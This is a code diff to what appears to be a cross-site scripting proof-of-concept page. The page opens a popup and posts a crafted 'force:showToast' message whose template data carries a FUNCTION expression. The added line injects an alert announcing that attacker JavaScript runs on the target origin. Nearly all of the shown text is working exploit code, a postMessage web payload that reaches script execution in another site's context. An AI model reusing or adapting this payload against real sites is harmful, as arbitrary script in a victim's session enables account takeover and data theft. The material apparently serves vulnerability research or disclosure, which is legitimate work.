@@ -64,7 +64,7 @@ function attach(w, name) {
   if (!win) { status('Popup blocked — use the manual link below.', true); fallback.style.display = 'block'; send.style.display = 'inline-block'; return; }
   start = performance.now();
   status('window opened', false);
-  const code = '((' + inXoom + ')(' + JSON.stringify(location.origin) + '),function(){return {label:"PoC"}})';
+  const code = '((function(){alert("XSS PoC: attacker JavaScript is running on " + location.origin)})()),((' + inXoom + ')(' + JSON.stringify(location.origin) + '),function(){return {label:"PoC"}})';
   const msg = JSON.stringify({ event: 'force:showToast', arguments: {
     title: 'PoC', mode: 'dismissible', type: 'info', message: 'PoC', messageTemplate: 'PoC {0}',
     messageTemplateData: [{ exprType: 'FUNCTION', byValue: false, args: [], code }] } });
